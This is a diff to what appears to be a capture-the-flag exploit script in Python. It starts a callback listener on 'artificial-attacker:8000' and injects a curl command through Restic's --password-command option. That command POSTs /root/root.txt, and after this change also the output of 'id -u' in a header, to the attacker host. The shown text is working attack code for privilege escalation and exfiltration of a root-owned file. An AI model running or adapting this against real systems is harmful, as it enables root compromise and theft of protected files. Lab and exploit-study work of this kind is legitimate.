@@ -38,7 +38,7 @@ EXPECTED = {
 }
 BASE_URL = "http://" + TARGET
 CALLBACK_URL = "http://artificial-attacker:8000"
-CAPTURE = {"loot": None, "root": None}
+CAPTURE = {"loot": None, "root": None, "root_uid": None}
 EVENTS = {"loot": threading.Event(), "root": threading.Event()}
 LOCK = threading.Lock()
 
@@ -54,6 +54,7 @@ class CaptureHandler(BaseHTTPRequestHandler):
                 EVENTS["loot"].set()
             elif self.path == "/root":
                 CAPTURE["root"] = body.decode("utf-8").strip()
+                CAPTURE["root_uid"] = self.headers.get("X-Uid")
                 EVENTS["root"].set()
                 # Return the actual repository password so Restic can finish check.
                 response = b"repo-pass"
@@ -443,6 +444,7 @@ def main():
 
             command = (
                 "check --password-command 'curl -fsS -X POST "
+                "-H \"X-Uid:$(id -u)\" "
                 "--data-binary @/root/root.txt "
                 "http://artificial-attacker:8000/root'"
             )
